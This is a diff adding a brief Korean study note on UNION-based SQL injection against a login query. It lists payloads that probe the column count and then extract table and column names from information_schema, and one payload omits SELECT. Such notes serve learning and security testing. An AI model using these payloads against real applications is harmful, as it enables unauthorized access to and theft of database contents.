@@ -1,0 +1,20 @@
+
+query: SELECT * FROM users WHERE uid='' and upw='';
+
+일때 다른 테이블의 내용을 찾아보는 방법
+=> UNION을 사용하면 두 테이블을 합쳐서 검색이 가능하다.
+
+1. 해당 테이블의 컬럼 개수를 모른다면 아무 값을 넣어 개수를 파악할 필요가 있음
+ex) ' UNION 1,2,3,4 -- <-마지막에 공백이 중요함
+1,2,3,4,5 등 크기를 늘리면서 칼럼의 수를 파악
+
+2. 해당 테이블의 이름을 찾을 필요가 있음
+1,2,3,4 ... 중에서 해당 값을 표시하는 부분에 값을 table_name으로 수정
+table_name은 sql의 고정된 값이다
+
+ex) ' UNION SELECT 1,table_name,3,4 FROM information_schema.tables WHERE table_schema=database() -- 
+
+3. 해당 테이블의 열 이름을 구할 필요가 있음
+ex) ' UNION SELECT 1,column_name,3,4 FROM information_schema.columns WHERE table_name="찾은 테이블 이름" -- 
+
+
